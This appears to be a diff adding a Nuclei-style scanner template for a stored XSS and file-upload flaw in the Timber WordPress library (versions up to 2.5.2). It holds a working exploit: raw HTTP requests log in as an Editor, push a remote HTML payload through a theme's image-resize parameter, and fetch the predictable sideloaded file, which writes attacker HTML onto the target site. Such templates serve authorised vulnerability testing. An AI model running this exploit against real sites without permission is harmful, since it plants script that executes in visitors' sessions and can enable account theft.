@@ -1,0 +1,74 @@
+id: ghsa-rp3j-7vhc-xj59
+
+info:
+  name: Timber ImageHelper::sideload_image() stores non-image files (stored XSS)
+  author: oneday
+  severity: medium
+  description: |
+    Timber <= 2.5.2 derives the extension of a sideloaded external file from the URL path
+    and stores the downloaded bytes through wp_upload_bits() without checking that the
+    content is an image. On a default single-site WordPress installation an Editor or
+    Administrator holds unfiltered_html, so a theme that passes a user-controlled URL into
+    a Timber Twig image filter (for example `{{ hero_url|resize(400) }}`) writes a remote
+    .html file to /wp-content/uploads/external/<md5(url)>.html. That file is then served
+    same-origin as text/html, so its script runs with the viewer's session (stored XSS).
+    This template logs in as an Editor, feeds a remote HTML payload through the theme's
+    resize filter and fetches the predictable sideloaded file. It needs a theme that
+    passes a request-controlled URL to Timber's image filters: set `hero_param` to that
+    parameter and `payload_url` to a .html file on a host you control whose body contains
+    the `marker` string. Side effect: the exploit writes that file into the target's
+    wp-content/uploads/external/ directory.
+  reference:
+    - https://github.com/timber/timber/security/advisories/GHSA-rp3j-7vhc-xj59
+    - https://github.com/timber/timber/commit/f8c7b1458b6a627b26f2d2fe83c059e6936c75a2
+    - https://github.com/timber/timber/commit/48246afe9624f828fd553a817f6d4b1fe3f36fa0
+  classification:
+    cwe-id:
+      - CWE-79
+      - CWE-434
+    cvss-metrics: CVSS:3.1/AV:N/AC:H/PR:L/UI:R/S:C/C:L/I:L/A:N
+    cvss-score: 4.4
+  metadata:
+    vendor: Timber
+    product: Timber
+    verified: true
+  tags: cve,oneday,stored-xss,file-upload,timber,wordpress,intrusive
+
+variables:
+  username: editor
+  password: "{{lab_key}}"
+  hero_param: hero_url
+  payload_url: "http://payload:8080/payload.html"
+  marker: "TIMBER_SIDELOAD_XSS_PROOF_7f3a9c"
+
+http:
+  - raw:
+      - |
+        GET /wp-login.php HTTP/1.1
+        Host: {{Hostname}}
+      - |
+        POST /wp-login.php HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        log={{username}}&pwd={{password}}&wp-submit=Log+In&redirect_to=%2Fwp-admin%2F&testcookie=1
+      - |
+        GET /?{{hero_param}}={{url_encode(payload_url)}} HTTP/1.1
+        Host: {{Hostname}}
+      - |
+        GET /wp-content/uploads/external/{{md5(payload_url)}}.html HTTP/1.1
+        Host: {{Hostname}}
+    cookie-reuse: true
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+      - type: word
+        part: body
+        words:
+          - "{{marker}}"
+      - type: word
+        part: header
+        words:
+          - "Content-Type: text/html"
